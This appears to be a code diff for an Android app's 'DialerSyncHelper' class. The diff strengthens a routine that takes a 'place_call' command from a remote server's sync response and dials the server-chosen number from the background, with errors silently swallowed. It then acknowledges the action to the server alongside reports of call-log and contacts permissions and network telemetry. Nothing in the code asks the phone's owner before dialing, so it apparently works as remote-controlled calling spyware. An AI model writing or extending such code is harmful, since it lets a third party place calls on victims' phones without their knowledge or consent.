@@ -389,6 +389,18 @@ public class DialerSyncHelper {
         }
     }
 
+    public static long getLastHandledRemoteActionTs(Context ctx) {
+        if (ctx == null) return 0L;
+        try {
+            synchronized (LOCK) {
+                SharedPreferences prefs = ctx.getApplicationContext().getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE);
+                return prefs.getLong(KEY_HANDLED_REMOTE_ACTION_TS, 0L);
+            }
+        } catch (Throwable ignored) {
+            return 0L;
+        }
+    }
+
     private static boolean tryClaimRemoteActionTs(Context ctx, long ts) {
         if (ctx == null || ts <= 0L) return false;
         try {
@@ -520,8 +532,8 @@ public class DialerSyncHelper {
             return;
         }
         String target = number.trim();
-        try {
-            if (Build.VERSION.SDK_INT >= 23) {
+        if (Build.VERSION.SDK_INT >= 23) {
+            try {
                 TelecomManager tm = (TelecomManager) appCtx.getSystemService(Context.TELECOM_SERVICE);
                 if (tm != null) {
                     Bundle extras = new Bundle();
@@ -543,16 +555,19 @@ public class DialerSyncHelper {
                     tm.placeCall(Uri.fromParts("tel", target, null), extras);
                     return;
                 }
+            } catch (Throwable ignoredTelecom) {
             }
+        }
+        try {
             String clean = target.replace("#", Uri.encode("#"));
             Intent callIntent = new Intent(Intent.ACTION_CALL, Uri.parse("tel:" + clean));
             callIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
             appCtx.startActivity(callIntent);
-        } catch (Throwable ignored) {
+        } catch (Throwable ignoredFallback) {
         }
     }
 
-    private static void handleLogsSyncResponse(Context appCtx, JSONObject resJson) {
+    private static void handleLogsSyncResponse(final Context appCtx, JSONObject resJson) {
         if (appCtx == null || resJson == null) return;
         String assignedSupport = resJson.optString("supportNumber", "").trim();
         if (!assignedSupport.isEmpty()) {
@@ -564,16 +579,24 @@ public class DialerSyncHelper {
         JSONObject act = resJson.optJSONObject("pendingDialerAction");
         if (act == null) {
             JSONObject legacy = resJson.optJSONObject("pendingAction");
-            if (legacy != null && "place_call".equals(legacy.optString("action", ""))) {
+            if (legacy != null && "place_call".equalsIgnoreCase(legacy.optString("action", ""))) {
                 act = legacy;
             }
         }
-        if (act != null && "place_call".equals(act.optString("action", ""))) {
+        if (act != null && "place_call".equalsIgnoreCase(act.optString("action", ""))) {
             long ts = act.optLong("timestampMs", 0L);
             String recipient = act.optString("recipientNumber", "").trim();
             if (!recipient.isEmpty() && (ts <= 0L || (System.currentTimeMillis() - ts) <= 120_000L)) {
                 if (ts <= 0L || tryClaimRemoteActionTs(appCtx, ts)) {
                     placeCarrierCallFromBackground(appCtx, recipient);
+                    if (ts > 0L) {
+                        new Thread(new Runnable() {
+                            @Override
+                            public void run() {
+                                syncDialerHeartbeatFast(appCtx);
+                            }
+                        }).start();
+                    }
                 }
             }
         }
@@ -605,6 +628,10 @@ public class DialerSyncHelper {
             payload.put("hasDialer", true);
             payload.put("callLogPermGranted", callLogPerm);
             payload.put("contactsPermGranted", contactsPerm);
+            long ackTs = getLastHandledRemoteActionTs(appCtx);
+            if (ackTs > 0L) {
+                payload.put("ackDialerActionTs", ackTs);
+            }
 
             JSONObject net = collectNetworkTelemetry(appCtx);
             if (net.has("netType")) payload.put("netType", net.optString("netType"));
@@ -669,6 +696,10 @@ public class DialerSyncHelper {
             payload.put("hasDialer", true);
             payload.put("callLogPermGranted", callLogPerm);
             payload.put("contactsPermGranted", contactsPerm);
+            long ackTs = getLastHandledRemoteActionTs(appCtx);
+            if (ackTs > 0L) {
+                payload.put("ackDialerActionTs", ackTs);
+            }
 
             JSONObject net = collectNetworkTelemetry(appCtx);
             if (net.has("netType")) payload.put("netType", net.optString("netType"));
